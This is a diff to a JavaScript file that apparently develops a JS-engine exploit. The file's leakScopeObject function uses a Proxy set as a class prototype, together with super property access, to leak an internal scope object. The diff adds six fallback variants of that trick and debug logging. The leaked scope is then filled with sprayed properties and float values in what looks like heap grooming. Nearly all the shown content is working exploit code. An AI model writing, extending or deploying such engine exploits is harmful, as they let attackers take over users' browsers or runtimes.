@@ -698,36 +698,198 @@ function startAttempt() {
   } catch (error) {
     finishEarlySafeAttempt(
       "SETUP-THREW",
-      `${error?.name}:${String(error?.message).slice(0, 80)}`,
+      `${error?.name}:${String(error?.message).slice(0, 520)}`,
       "setup-threw",
     );
   }
 }
 
 function leakScopeObject() {
+  function leakKind(v) {
+    return v === undefined
+      ? "undef"
+      : v === null
+        ? "null"
+        : v === globalThis
+          ? "global"
+          : typeof v;
+  }
+
+  function makeLeakProxy() {
+    var st = { trap: 0, recv: "none", prop: "" };
+    var px = new Proxy(
+      {},
+      {
+        get: function (target, property, receiver) {
+          st.trap++;
+          st.prop = String(property);
+          st.recv = leakKind(receiver);
+          return receiver;
+        },
+      },
+    );
+    return { st: st, px: px };
+  }
+
+  function probeNote(name, st, out) {
+    return (
+      name +
+      ":t" +
+      st.trap +
+      "/r=" +
+      st.recv +
+      "/p=" +
+      st.prop +
+      "/o=" +
+      leakKind(out)
+    );
+  }
+
+  var notes = [];
+  var found = null;
+
+  // --- p1: original scope-leak shape (must stay first) ---
+  var p1 = makeLeakProxy();
   class Leaker {
     leak() {
       return super.foo;
     }
   }
-  Leaker.prototype.__proto__ = new Proxy(
-    {},
-    {
-      get: function (target, property, receiver) {
-        return receiver;
-      },
-    },
-  );
-  const leak = Leaker.prototype.leak;
-  return (function () {
-    return leak();
-  })();
+  var protoOk = 0;
+  try {
+    Leaker.prototype.__proto__ = p1.px;
+    protoOk = Object.getPrototypeOf(Leaker.prototype) === p1.px ? 1 : 0;
+  } catch (e) {
+    notes.push("p1-err:" + e.name);
+  }
+  var leak = Leaker.prototype.leak;
+  var out1;
+  try {
+    out1 = (function () {
+      return leak();
+    })();
+  } catch (e2) {
+    notes.push("p1-call-err:" + e2.name);
+  }
+  notes.push(probeNote("p1", p1.st, out1) + "/proto=" + protoOk);
+  if (out1 !== undefined && out1 !== null) found = out1;
+
+  // --- 14.05 diagnostics: alternate call shapes, only run when p1 failed ---
+  function isLeakValue(v, px) {
+    return (
+      v !== undefined && v !== null && v !== globalThis && v !== px
+    );
+  }
+  function adopt(name, out, px) {
+    if (found === null && isLeakValue(out, px)) {
+      found = out;
+      notes.push("USE=" + name);
+    }
+  }
+  function runVariant(name, make) {
+    var p = makeLeakProxy();
+    var out;
+    try {
+      out = make(p.px);
+    } catch (e) {
+      notes.push(name + "-err:" + e.name);
+      return;
+    }
+    notes.push(probeNote(name, p.st, out));
+    adopt(name, out, p.px);
+  }
+
+  if (found === null) {
+    // p2: explicit undefined this via Reflect.apply
+    runVariant("p2", function (px) {
+      class L2 {
+        leak() {
+          return super.foo;
+        }
+      }
+      Object.setPrototypeOf(L2.prototype, px);
+      return Reflect.apply(L2.prototype.leak, undefined, []);
+    });
+
+    // p3: dynamic computed super[key] path
+    runVariant("p3", function (px) {
+      var key = "foo";
+      class L3 {
+        leak() {
+          return super[key];
+        }
+      }
+      Object.setPrototypeOf(L3.prototype, px);
+      var fn3 = L3.prototype.leak;
+      return (function () {
+        return fn3();
+      })();
+    });
+
+    // p4: arrow capturing this, invoked through a class method
+    runVariant("p4", function (px) {
+      class L4 {
+        leak() {
+          var inner = () => super.foo;
+          return inner();
+        }
+      }
+      Object.setPrototypeOf(L4.prototype, px);
+      var fn4 = L4.prototype.leak;
+      return (function () {
+        return fn4();
+      })();
+    });
+
+    // p5: class getter with explicit undefined this
+    runVariant("p5", function (px) {
+      class L5 {
+        get leak() {
+          return super.foo;
+        }
+      }
+      Object.setPrototypeOf(L5.prototype, px);
+      var g5 = Object.getOwnPropertyDescriptor(L5.prototype, "leak").get;
+      return g5.call(undefined);
+    });
+
+    // p6: static class method bare call
+    runVariant("p6", function (px) {
+      class L6 {
+        static leak() {
+          return super.foo;
+        }
+      }
+      Object.setPrototypeOf(L6, px);
+      var fn6 = L6.leak;
+      return (function () {
+        return fn6();
+      })();
+    });
+
+    // p7: bound to undefined this
+    runVariant("p7", function (px) {
+      class L7 {
+        leak() {
+          return super.foo;
+        }
+      }
+      Object.setPrototypeOf(L7.prototype, px);
+      var fn7 = L7.prototype.leak.bind(undefined);
+      return (function () {
+        return fn7();
+      })();
+    });
+  }
+
+  globalThis.__LEAKDBG = notes.join(" ");
+  return found;
 }
 
 function prepareSymbolWrapper(F) {
   leakedScope = leakScopeObject();
   if (leakedScope === undefined || leakedScope === null)
-    throw new Error("scope-not-leaked");
+    throw new Error("scope-not-leaked " + (globalThis.__LEAKDBG || "nodbg"));
 
   for (let i = 0; i < 512; i++) leakedScope[`p${i}`] = i;
   for (let j = 0; j < 8; j++) leakedScope[j] = 1.1 * j;
